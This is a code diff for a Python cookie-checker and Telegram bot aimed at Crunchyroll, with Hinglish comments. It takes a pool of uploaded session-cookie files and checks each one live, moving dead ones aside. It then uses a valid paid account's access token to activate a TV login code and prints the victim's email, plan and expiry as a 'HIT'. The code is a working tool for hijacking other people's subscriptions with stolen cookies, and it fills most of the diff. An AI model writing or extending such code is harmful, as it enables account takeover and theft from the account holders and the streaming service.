+        "clean_code": clean_code,
+        "endpoint": TV_ACTIVATE_URL,
+        "anon_id": anon_id,
+        "status_code": None,
+        "response_body": None,
+        "error": None,
+    }
 
-    vault_count = count_vault_accounts()
-    with stats_lock:
-        msg = (
-            f"📊 <b>Crunchyroll Bot Statistics</b>\n\n"
-            f"🗄️ <b>Accounts in vault:</b> {vault_count}\n"
-            f"📺 <b>Total logins attempted:</b> {stats['total_logins']}\n"
-            f"✅ <b>Successful:</b> {stats['successful']}\n"
-            f"❌ <b>Failed (dead/free):</b> {stats['failed']}\n"
-            f"🚫 <b>Codes rejected:</b> {stats['codes_rejected']}\n"
-            f"⏰ <b>Bot started:</b> {stats['started_at']}\n"
-        )
-    await update.message.reply_text(msg, parse_mode=ParseMode.HTML, reply_to_message_id=message_id)
+    if len(clean_code) < 5:
+        debug_info["error"] = "Invalid code length"
+        log.warning(f"[TV-DEBUG] Invalid TV code format: '{user_code}' -> '{clean_code}'")
+        return False, "❌ TV Code galat format mein hai (e.g. ABCD12).", debug_info
 
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
+        "Accept": "application/json, text/plain, */*",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Authorization": f"Bearer {access_token}",
+        "Content-Type": "application/json",
+        "Origin": "https://www.crunchyroll.com",
+        "Referer": "https://www.crunchyroll.com/activate",
+        "ETP-Anonymous-Id": anon_id,
+    }
+    payload = {"user_code": clean_code}
 
-def main():
-    if not BOT_TOKEN:
-        raise RuntimeError("BOT_TOKEN environment variable is missing!")
+    log.debug(f"[TV-DEBUG] Sending POST -> {TV_ACTIVATE_URL}")
+    log.debug(f"[TV-DEBUG] Payload: {payload} | Anon-ID: {anon_id}")
 
-    os.makedirs(VAULT_DIR, exist_ok=True)
-    print("=" * 50)
-    print("  Crunchyroll TV Login Bot (Lightweight)")
-    print("=" * 50)
-    print(f"[*] Accounts in vault: {count_vault_accounts()}")
-    print(f"[*] Proxies loaded: {len(proxies_list)}")
-    print(f"[*] Admin IDs: {ADMIN_IDS}")
-
-    app = Application.builder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start))
-    app.add_handler(CommandHandler("tv", tv_command))
-    app.add_handler(CommandHandler("upload", upload_command))
-    app.add_handler(CommandHandler("stats", stats_command))
-
-    print("[*] Bot started! Press Ctrl+C to stop.")
-    app.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
-
-
-if __name__ == "__main__":
     try:
-        main()
-    except KeyboardInterrupt:
-        print("\n[!] Stopped.")
-        sys.exit(0)
+        resp = SESSION.post(TV_ACTIVATE_URL, headers=headers, json=payload, timeout=15)
+        debug_info["status_code"] = resp.status_code
+        debug_info["response_body"] = resp.text[:400]
+
+        log.debug(f"[TV-DEBUG] Response HTTP {resp.status_code} | Body: {resp.text[:300]}")
+
+        if resp.status_code in (200, 204):
+            return True, f"✅ TV Activated! Code: {clean_code}", debug_info
+
+        # Parse exact Crunchyroll error reason
+        err_msg = f"HTTP {resp.status_code}"
+        try:
+            err_json = resp.json()
+            code_err = err_json.get("code") or err_json.get("error") or err_json.get("message")
+            if code_err:
+                err_msg = f"{err_msg} ({code_err})"
+        except Exception:
+            pass
+
+        debug_info["error"] = err_msg
+        return False, f"❌ TV Activation Failed: {err_msg}", debug_info
+
+    except Exception as e:
+        debug_info["error"] = str(e)
+        log.exception(f"[TV-DEBUG] Network/Request crash during TV activation: {e}")
+        return False, f"❌ Network Error: {str(e)[:60]}", debug_info
+
+
+def activate_tv_from_pool(user_code: str) -> Dict:
+    """
+    BOT FUNCTION: Saved cookies folder mein se ek-ek karke live scan karta hai.
+    Pehli working/paid cookie milte hi TV code activate karke result + debug log return karta hai.
+    """
+    cookie_files = sorted(SAVED_COOKIES_DIR.glob("*.txt"))
+    log.info(f"[TV-POOL] Starting TV Activation for '{user_code}' | Pool size: {len(cookie_files)}")
+
+    if not cookie_files:
+        return {
+            "success": False,
+            "message": "⚠️ Saved cookies folder khaali hai! Pehle cookies upload karein.",
+            "scanned": 0,
+            "debug": "SAVED_COOKIES_DIR is empty"
+        }
+
+    scanned = 0
+    for fp in cookie_files:
+        scanned += 1
+        log.info(f"[TV-POOL] [{scanned}/{len(cookie_files)}] Scanning: {fp.name}")
+
+        is_valid, acc_info, reason = check_single_cookie_live(fp)
+
+        if not is_valid:
+            log.info(f"[TV-POOL] Dead/Free ({reason}) -> Moving {fp.name} to dead_cookies/")
+            shutil.move(str(fp), str(DEAD_COOKIES_DIR / fp.name))
+            continue
+
+        # Valid account found! Move to working_cookies & activate TV
+        log.info(f"[TV-POOL] Live Account Found: {acc_info['email']} ({acc_info['plan']})")
+        working_dest = WORKING_COOKIES_DIR / fp.name
+        shutil.copy2(str(fp), str(working_dest))
+
+        tv_ok, tv_msg, tv_debug = activate_tv_code(
+            access_token=acc_info["access_token"],
+            user_code=user_code,
+            device_id=acc_info.get("device_id")
+        )
+
+        if tv_ok:
+            return {
+                "success": True,
+                "message": (
+                    f"🎉 **TV Login Successful!**\n"
+                    f"📺 **Code:** `{tv_debug['clean_code']}`\n"
+                    f"📧 **Account:** `{acc_info['email']}`\n"
+                    f"💎 **Plan:** `{acc_info['plan']}` (Exp: `{acc_info['expiry']}`)\n"
+                    f"🔍 **Cookies Scanned:** `{scanned}`"
+                ),
+                "account": acc_info,
+                "scanned": scanned,
+                "debug": tv_debug
+            }
+        else:
+            # Agar TV code hi invalid/expired hai toh loop rok do (account ki galti nahi hai)
+            if tv_debug.get("status_code") in (400, 404):
+                return {
+                    "success": False,
+                    "message": (
+                        f"❌ **TV Code Invalid ya Expire ho gaya hai!**\n"
+                        f"🛠 **Debug:** `HTTP {tv_debug['status_code']} - {tv_debug['response_body']}`"
+                    ),
+                    "scanned": scanned,
+                    "debug": tv_debug
+                }
+
+    return {
+        "success": False,
+        "message": f"❌ Saari {scanned} cookies check ho gayin, koi active paid account nahi mila.",
+        "scanned": scanned,
+        "debug": "All pool cookies exhausted"
+    }
+
+
+# ==============================================================================
+# 5. STANDALONE CLI MODE (Original Checker + Upload + TV Test)
+# ==============================================================================
+if __name__ == "__main__":
+    print("\n=== CRUNCHYROLL BOT ENGINE & DEBUGGER ===")
+    print("1. Upload Cookies to Pool (Zero-Scan Save)")
+    print("2. Activate TV Code (Live Scan from Pool + Debug)")
+    print("3. Original Bulk Checker (Scan all saved_cookies)")
+    ch = input("\nSelect [1/2/3]: ").strip()
+
+    if ch == "1":
+        path = input("Enter cookie file/zip path: ").strip().strip('"')
+        res = save_uploaded_cookies(path)
+        print(f"Done -> Saved: {res['saved']}, Skipped: {res['skipped']}, Total in Pool: {res['total_pool']}")
+
+    elif ch == "2":
+        code = input("Enter TV Code: ").strip()
+        out = activate_tv_from_pool(code)
+        print("\n--- RESULT ---")
+        print(out["message"])
+        print("\n--- DEBUG LOG ---")
+        print(json.dumps(out["debug"], indent=2))
+
+    elif ch == "3":
+        files = list(SAVED_COOKIES_DIR.glob("*.txt"))
+        print(f"Checking {len(files)} files in saved_cookies...")
+        for fp in files:
+            ok, info, rsn = check_single_cookie_live(fp)
+            if ok:
+                print(f"[HIT] {info['email']} | {info['plan']} | Exp: {info['expiry']}")
+                shutil.copy2(str(fp), str(WORKING_COOKIES_DIR / fp.name))
+            else:
+                print(f"[DEAD] {fp.name} -> {rsn}")
+                shutil.move(str(fp), str(DEAD_COOKIES_DIR / fp.name))
